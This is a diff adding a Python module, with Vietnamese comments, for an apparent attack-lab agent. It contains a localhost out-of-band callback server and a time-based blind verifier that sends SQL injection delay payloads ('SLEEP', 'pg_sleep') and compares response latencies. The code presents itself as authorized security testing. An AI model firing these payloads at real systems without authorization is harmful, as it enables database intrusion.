@@ -1,0 +1,217 @@
+"""Blind / Out-of-Band (OOB) verification for authorized lab targets.
+
+Hai cơ chế kiểm chứng mù, dùng khi response không phản ánh trực tiếp kết quả:
+
+1. **Time-based blind**: gửi payload gây trễ phía server (``SLEEP``/``pg_sleep``)
+   rồi so độ trễ với baseline lành. Nếu độ trễ quan sát ≈ độ trễ yêu cầu
+   (trừ sai số) thì payload đã thực thi — kể cả khi WAF/app không trả dữ liệu.
+2. **OOB callback server**: HTTP server nhỏ chạy trên localhost, nhận hit từ
+   server mục tiêu khi payload chứa URL callback (điển hình: SSRF qua
+   ``/books/fetch-cover/?url=<callback>``). Mỗi lần kiểm thử dùng token riêng
+   để không lẫn hit giữa các case.
+
+Chỉ dùng trong lab (bind 127.0.0.1, token ngẫu nhiên, tự tắt khi xong).
+"""
+
+from __future__ import annotations
+
+import logging
+import secrets
+import threading
+import time
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from typing import Any, Callable
+from urllib.parse import urlparse
+
+logger = logging.getLogger("attack_lab.agent.oob")
+
+
+class OOBCallbackServer:
+    """HTTP server nhỏ ghi lại mọi request chạm vào URL callback có token."""
+
+    def __init__(self, host: str = "127.0.0.1", port: int = 0) -> None:
+        self.host = host
+        self._requested_port = port
+        self._server: ThreadingHTTPServer | None = None
+        self._thread: threading.Thread | None = None
+        self._lock = threading.Lock()
+        self._hits: dict[str, list[dict[str, Any]]] = {}
+
+    # -- vòng đời ---------------------------------------------------------
+    def start(self) -> str:
+        """Khởi động server trên cổng tạm (port=0) và trả về base URL."""
+        if self._server is not None:
+            return self.base_url
+        server = self
+
+        class _Handler(BaseHTTPRequestHandler):
+            def _record(self) -> None:
+                parsed = urlparse(self.path)
+                token = parsed.path.strip("/").split("/")[0] if parsed.path.strip("/") else ""
+                length = int(self.headers.get("Content-Length") or 0)
+                body = self.rfile.read(length) if length > 0 else b""
+                hit = {
+                    "token": token,
+                    "method": self.command,
+                    "path": self.path,
+                    "time": time.time(),
+                    "client": self.client_address[0],
+                    "user_agent": self.headers.get("User-Agent"),
+                    "body": body[:500].decode("utf-8", errors="replace"),
+                }
+                with server._lock:
+                    server._hits.setdefault(token, []).append(hit)
+                logger.info("OOB callback hit: token=%s method=%s", token, self.command)
+
+            def do_GET(self) -> None:  # noqa: N802
+                self._record()
+                self.send_response(200)
+                self.send_header("Content-Type", "text/plain")
+                self.end_headers()
+                self.wfile.write(b"ok")
+
+            def do_POST(self) -> None:  # noqa: N802
+                self._record()
+                self.send_response(200)
+                self.send_header("Content-Type", "text/plain")
+                self.end_headers()
+                self.wfile.write(b"ok")
+
+            def log_message(self, *args: Any) -> None:  # noqa: ANN401
+                pass
+
+        self._server = ThreadingHTTPServer((self.host, self._requested_port), _Handler)
+        self._server.daemon_threads = True
+        self._thread = threading.Thread(target=self._server.serve_forever, daemon=True)
+        self._thread.start()
+        logger.info("OOB callback server listening on %s", self.base_url)
+        return self.base_url
+
+    def stop(self) -> None:
+        """Dừng server (idempotent)."""
+        if self._server is not None:
+            self._server.shutdown()
+            self._server.server_close()
+            self._server = None
+            self._thread = None
+
+    # -- token & hit ------------------------------------------------------
+    @property
+    def base_url(self) -> str:
+        port = self._server.server_address[1] if self._server else self._requested_port
+        return f"http://{self.host}:{port}"
+
+    @property
+    def is_running(self) -> bool:
+        return self._server is not None
+
+    def new_token(self, label: str = "") -> str:
+        """Sinh token riêng cho một lần kiểm thử (gắn vào URL callback)."""
+        return f"{label}-{secrets.token_urlsafe(8)}" if label else secrets.token_urlsafe(12)
+
+    def callback_url(self, token: str) -> str:
+        return f"{self.base_url}/{token}"
+
+    def hits(self, token: str) -> list[dict[str, Any]]:
+        with self._lock:
+            return list(self._hits.get(token, []))
+
+    def wait_for_hit(self, token: str, timeout: float = 5.0) -> list[dict[str, Any]]:
+        """Poll tới khi có hit hoặc hết timeout; trả về danh sách hit (có thể rỗng)."""
+        deadline = time.monotonic() + max(0.0, timeout)
+        while time.monotonic() < deadline:
+            found = self.hits(token)
+            if found:
+                return found
+            time.sleep(0.05)
+        return self.hits(token)
+
+
+def time_based_verdict(
+    baseline_ms: float,
+    probe_ms: float,
+    delay_s: float,
+    margin_s: float = 0.5,
+) -> bool:
+    """Kết luận time-based blind: True khi probe trễ hơn baseline ≈ delay yêu cầu.
+
+    Ngưỡng: ``probe - baseline >= (delay_s - margin_s) * 1000``. Margin trừ hao
+    jitter mạng/lab; baseline nên là trung vị của vài lần đo lành.
+    """
+    threshold_ms = max(0.0, (delay_s - margin_s)) * 1000.0
+    return (probe_ms - baseline_ms) >= threshold_ms
+
+
+# Payload gây trễ theo họ tấn công (chỉ dùng khi target hỗ trợ hàm tương ứng;
+# nếu backend không hỗ trợ thì verdict luôn False — không kết luận sai).
+DELAY_PAYLOADS: dict[str, list[str]] = {
+    "SQL_INJECTION": [
+        "' OR SLEEP({delay})-- ",
+        "' AND SLEEP({delay})-- ",
+        "'; SELECT pg_sleep({delay})-- ",
+        "' OR pg_sleep({delay})-- ",
+    ],
+}
+
+
+class BlindVerifier:
+    """Kiểm chứng time-based blind qua một hàm đo latency có sẵn (sync).
+
+    ``measure_fn(payload)`` nhận payload (``None`` = request lành) và trả về
+    latency_ms (float) hoặc object/dict có ``latency_ms``. Runner truyền một
+    closure tự đóng gói params/json theo request_type của case.
+    """
+
+    def __init__(
+        self,
+        delay_s: float = 2.0,
+        margin_s: float = 0.5,
+        baseline_samples: int = 2,
+    ) -> None:
+        self.delay_s = delay_s
+        self.margin_s = margin_s
+        self.baseline_samples = max(1, baseline_samples)
+
+    @staticmethod
+    def _latency_of(result: Any) -> float:
+        if result is None:
+            return 0.0
+        if isinstance(result, (int, float)):
+            return float(result)
+        if isinstance(result, dict):
+            return float(result.get("latency_ms") or 0.0)
+        return float(getattr(result, "latency_ms", 0.0) or 0.0)
+
+    def verify(self, family: str, measure_fn: Callable[[str | None], Any]) -> dict[str, Any]:
+        """Chạy kiểm chứng time-based blind cho một họ tấn công.
+
+        Trả về dict có ``confirmed`` + các số đo để báo cáo đối chiếu.
+        """
+        samples = sorted(self._latency_of(measure_fn(None)) for _ in range(self.baseline_samples))
+        mid = len(samples) // 2
+        baseline_ms = samples[mid] if len(samples) % 2 == 1 else (samples[mid - 1] + samples[mid]) / 2.0
+        delay_payloads = DELAY_PAYLOADS.get(family.upper(), [])
+        attempts: list[dict[str, Any]] = []
+        confirmed = False
+        for template in delay_payloads:
+            probe_payload = template.format(delay=int(self.delay_s))
+            probe_ms = self._latency_of(measure_fn(probe_payload))
+            verdict = time_based_verdict(baseline_ms, probe_ms, self.delay_s, self.margin_s)
+            attempts.append(
+                {
+                    "payload": probe_payload,
+                    "probe_ms": round(probe_ms, 2),
+                    "confirmed": verdict,
+                }
+            )
+            if verdict:
+                confirmed = True
+                break
+        return {
+            "family": family,
+            "delay_s": self.delay_s,
+            "baseline_ms": round(baseline_ms, 2),
+            "threshold_ms": round(max(0.0, (self.delay_s - self.margin_s)) * 1000.0, 2),
+            "confirmed": confirmed,
+            "attempts": attempts,
+        }
